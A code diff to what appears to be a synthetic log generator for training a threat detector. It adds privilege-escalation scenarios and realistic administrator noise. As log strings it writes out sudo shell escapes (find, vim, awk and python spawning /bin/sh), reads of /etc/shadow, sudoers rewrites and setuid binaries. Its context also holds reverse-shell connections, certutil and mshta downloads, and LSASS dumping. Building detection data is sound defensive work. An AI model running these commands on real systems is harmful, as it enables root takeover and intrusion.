@@ -32,6 +32,21 @@ def sudo(t, user, host, cmd):
     return "linux", f"{at(t).isoformat()} {host} sudo: {user} : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND={cmd}"
 
 
+def refused(t, user, host, cmd):
+    return "linux", f"{at(t).isoformat()} {host} sudo: {user} : command not allowed ; TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND={cmd}"
+
+
+def setuid(t, user, host, path):
+    """auditd writes one record with the program and one with the file."""
+    stamp = f"node={host} type=%s msg=audit({t:.3f}:{int(t * 1000) % 1000000})"
+    return [("linux", stamp % "SYSCALL" + f': arch=c000003e syscall=268 success=yes a2=9ed auid=1001 comm="chmod" key="setuid_bit" SYSCALL=fchmodat AUID="{user}"'),
+            ("linux", stamp % "PATH" + f': item=0 name="{path}" mode=0100755 nametype=NORMAL')]
+
+
+def sudoers(t, user, host, tool="tee"):
+    return "linux", f'node={host} type=SYSCALL msg=audit({t:.3f}:993): arch=c000003e syscall=257 success=yes auid=1001 comm="{tool}" exe="/usr/bin/{tool}" key="sudoers_write" SYSCALL=openat AUID="{user}"'
+
+
 def cron(t, user, host):
     return "linux", f'node={host} type=SYSCALL msg=audit({t:.3f}:991): arch=c000003e syscall=257 success=yes auid=1001 comm="tee" exe="/usr/bin/tee" key="cron_persist" AUID="{user}"'
 
@@ -85,12 +100,22 @@ def benign(r, t, ip):
     if kind == "office":
         out = [logon(x, u, ip, r.random() > .35) for x in times(r.randint(1, 7))]
         return kind, out + [tgs(x, u, ip, r.choice(SPNS), False) for x in times(r.randint(0, 5))]
-    if kind == "nat":       # shared address: several people mistype after a password change
-        return kind, [logon(x, r.choice(USERS), ip, r.random() > .3) for x in times(r.randint(8, 28))]
+    if kind == "nat":       # shared address, busy or quiet: several people mistype after a password change
+        return kind, [logon(x, r.choice(USERS), ip, r.random() > .3) for x in times(r.choice([r.randint(2, 7), r.randint(8, 28)]))]
     if kind == "admin":
         ts, host = times(7), r.choice(["recon-db", "support-assistant"])
         out = [ssh(ts[0], u, ip, r.random() > .3, host)] * first + [ssh(ts[1], u, ip, True, host)]
         out += [sudo(x, u, host, "/usr/bin/systemctl restart app") for x in ts[2:2 + r.randint(1, 4)]]
+        if r.random() < .25:     # administrators do open root shells, edit sudo rules and mistype
+            out.append(sudo(ts[2] + 1, u, host, "/usr/bin/bash"))
+        if r.random() < .12:
+            out += [sudo(ts[3], u, host, "/usr/sbin/visudo"), sudoers(ts[3] + 1, u, host, "visudo")]
+        if r.random() < .1:
+            out.append(refused(ts[2] + 2, u, host, "/usr/bin/systemctl"))
+        if r.random() < .04:
+            out.append(sudo(ts[4], u, host, "/usr/bin/find /srv -name old -exec sh -c gzip {} ;"))
+        if r.random() < .02:
+            out += setuid(ts[4] + 1, u, host, "/usr/local/bin/backup-helper")
         return kind, out + ([cron(ts[6], u, host)] if r.random() < .3 else [])
     if kind == "cdn":       # hashed asset names look a little like tunnelling
         return kind, [dns(x, ip, f"{junk(r, r.randint(10, 26), '0123456789abcdef')}.cdn.example") for x in times(r.randint(4, 35))]
@@ -117,7 +142,8 @@ def benign(r, t, ip):
 
 def malicious(r, t, ip, kind=None):
     times = lambda n: sorted(t + r.uniform(0, 290) for _ in range(n))
-    u, kind = r.choice(USERS), kind or r.choice(["spray", "roast", "arp", "tunnel", "linux", "winpersist", "shell"])
+    again = lambda log: [log] * (r.random() < .5)      # attackers reconnect as often as administrators, so a logon count proves nothing
+    u, kind = r.choice(USERS), kind or r.choice(["spray", "roast", "arp", "tunnel", "linux", "winpersist", "shell", "privesc"])
     if kind == "spray":
         n = r.randint(5, 30)
         return kind, [logon(x, v, ip, False) for x, v in zip(times(n), r.sample(USERS, n))]
@@ -132,21 +158,37 @@ def malicious(r, t, ip, kind=None):
         n, host = r.randint(2, 12), r.choice(["recon-db", "support-assistant"])
         looks = r.randint(0, 3)      # varied, so the model cannot learn an exact sudo count
         ts = times(n + looks + 3)
-        return kind, ([ssh(x, u, ip, False, host) for x in ts[:n]] + [ssh(ts[n], u, ip, True, host),
+        return kind, ([ssh(x, u, ip, False, host) for x in ts[:n]] + [ssh(ts[n], u, ip, True, host), *again(ssh(ts[n] + 1, u, ip, True, host)),
                 *(sudo(x, u, host, "/usr/bin/id") for x in ts[n + 1:n + 1 + looks]),
                 sudo(ts[-2], u, host, "/usr/bin/tee /etc/cron.d/sync"), cron(ts[-1], u, host)])
     if kind == "winpersist":       # a guessed or stolen password, attack commands, then a way back in
         host, ts = r.choice(WINHOSTS), times(16)
-        out = [logon(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [logon(ts[7], u, ip, True, host)]
+        out = [logon(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [logon(ts[7], u, ip, True, host)] + again(logon(ts[7] + 1, u, ip, True, host))
         out += [proc(x, u, host, r.choice([f"powershell.exe -nop -enc {junk(r, 60)}", "rundll32.exe comsvcs.dll, MiniDump 612 C:\\t.dmp full", "vssadmin.exe delete shadows /all",
                 "certutil.exe -urlcache -f http://10.20.0.9/a a.exe", "net.exe user support P4ss /add"])) for x in ts[8:8 + r.randint(0, 3)]]
         return kind, out + [persist(x, u, host, r.choice(["run_key", "task", "service", "wmi"]), "C:\\Users\\Public\\a.exe") for x in ts[12:12 + r.randint(1, 3)]]
     if kind == "shell":            # a reverse shell, sometimes with a systemd unit to keep it
         host, ts = r.choice(["recon-db", "support-assistant"]), times(16)
-        out = [ssh(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [ssh(ts[7], u, ip, True, host)]
+        out = [ssh(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [ssh(ts[7], u, ip, True, host)] + again(ssh(ts[7] + 1, u, ip, True, host))
         for x in ts[8:8 + r.randint(1, 3)]:
             out += connect(x, u, host, r.choice(["bash", "sh", "nc", "python3"]), "10.20.0.66", r.choice([4444, 1337, 9001, 443, r.randint(20000, 60000)]))
         return kind, out + ([unit(ts[14], u, host)] if r.random() < .5 else [])
+    if kind == "privesc":          # an ordinary account becomes root, or keeps a way to do so again
+        host, ts = r.choice(["recon-db", "support-assistant"]), times(16)
+        out = [ssh(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [ssh(ts[7], u, ip, True, host)] + again(ssh(ts[7] + 1, u, ip, True, host))
+        out += [refused(x, u, host, "/usr/bin/cat /etc/shadow") for x in ts[8:8 + r.randint(0, 3)]]
+        for x, how in zip(ts[11:], r.sample(["trick", "setuid", "sudoers"], r.randint(1, 3))):
+            if how == "trick":
+                out.append(sudo(x, u, host, r.choice(["/usr/bin/find . -exec /bin/sh ; -quit", "/usr/bin/vim -c :!/bin/sh", "/usr/bin/awk BEGIN {system(\"/bin/sh\")}",
+                                                      "/usr/bin/env /bin/sh", "/usr/bin/python3 -c import os; os.system(\"/bin/sh\")", "/tmp/update"])))
+            elif how == "setuid":
+                out += setuid(x, u, host, r.choice(["/tmp/.x", "/var/tmp/sh", "/usr/local/bin/ping6"]))
+            else:
+                out += [sudo(x, u, host, f"/usr/bin/tee /etc/sudoers.d/{u}"), sudoers(x + .1, u, host)]
+        return kind, out + ([r.choice([cron, unit])(ts[15], u, host)] if r.random() < .4 else [])      # root first, then a backdoor
+    if kind == "drift_privesc":    # unseen variant: valid password, then a shell typed inside a pager or editor, which sudo does not log
+        host, ts = r.choice(["recon-db", "support-assistant"]), times(2)
+        return kind, [ssh(ts[0], u, ip, True, host), sudo(ts[1], u, host, r.choice(["/usr/bin/less /var/log/syslog", "/usr/bin/vim /etc/hosts", "/usr/bin/man ls"]))]
     if kind == "drift_persist":    # unseen variant: valid password, one autostart entry, a tool that is on no list
         host, ts = r.choice(WINHOSTS), times(3)
         return kind, [logon(ts[0], u, ip, True, host), proc(ts[1], u, host, "mshta.exe http://10.20.0.9/a.hta"), persist(ts[2], u, host, r.choice(["run_key", "task", "service", "wmi"]), "C:\\Users\\Public\\b.exe")]
@@ -243,6 +285,7 @@ def scenarios(t=START + 3000):
          [tgs(t + 130 + i * 3, "user18", "10.20.2.77", s) for i, s in enumerate(SPNS[:9])]
     h = "support-assistant"
     lin = [ssh(t + 20 + i * 4, "user05", "10.20.3.88", False, h) for i in range(9)] + \
-          [ssh(t + 70, "user05", "10.20.3.88", True, h), sudo(t + 90, "user05", h, "/usr/bin/tee /etc/cron.d/sync"), cron(t + 92, "user05", h)]
+          [ssh(t + 70, "user05", "10.20.3.88", True, h), sudo(t + 80, "user05", h, "/usr/bin/find /etc/hostname -exec /bin/sh ;"),
+           sudo(t + 90, "user05", h, "/usr/bin/tee /etc/cron.d/sync"), cron(t + 92, "user05", h)]
     noise = [log for i in range(12) for log in benign(r, t, f"10.20.9.{10 + i}")[1]]
     return {"network": net, "windows_ad": ad, "linux": lin}, noise
